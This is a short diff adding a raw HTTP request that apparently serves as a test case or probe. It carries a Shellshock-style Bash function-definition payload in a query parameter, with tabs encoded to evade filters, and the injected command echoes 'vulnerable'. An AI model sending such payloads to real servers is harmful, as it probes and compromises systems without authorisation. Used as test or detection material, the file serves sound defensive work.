@@ -1,0 +1,4 @@
+GET /a?s=()%09{%09:;};%09echo%09vulnerable HTTP/1.1
+Host: demo.example.com
+Connection: close
+
